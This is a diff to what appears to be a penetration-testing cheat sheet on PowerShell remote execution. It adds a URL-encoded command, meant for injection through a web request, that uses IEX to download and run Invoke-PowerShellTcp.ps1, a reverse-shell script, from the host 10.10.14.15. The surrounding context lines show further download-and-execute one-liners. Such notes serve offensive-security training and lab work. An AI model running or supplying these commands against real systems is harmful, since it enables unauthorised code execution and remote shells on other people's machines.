@@ -7,6 +7,7 @@ Normally use in remote execution
 * `powershell.exe (New-Object System.Net.WebClient).DownloadFile("https://example.com/archive.zip", "C:\Windows\Temp\archive.zip")`
 * **`powershell.exe "IEX(New-Object Net.WebClient).downloadString('http:///<script>')"`**
 * `powershell full path: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe C:\Windows\Sysnative\WindowsPowerShell\v1.0\powershell.exe`
+* In web URL: **`C%3a\Windows\SysNative\WindowsPowershell\v1.0\powershell.exe+IEX(New-Object+Net.Webclient).downloadString('http%3a//10.10.14.15/Invoke-PowerShellTcp.ps1')`**
 
 If already in Powershell cmd
 * To run `"IEX(New-Object Net.WebClient).downloadString('http:///<script>')"`
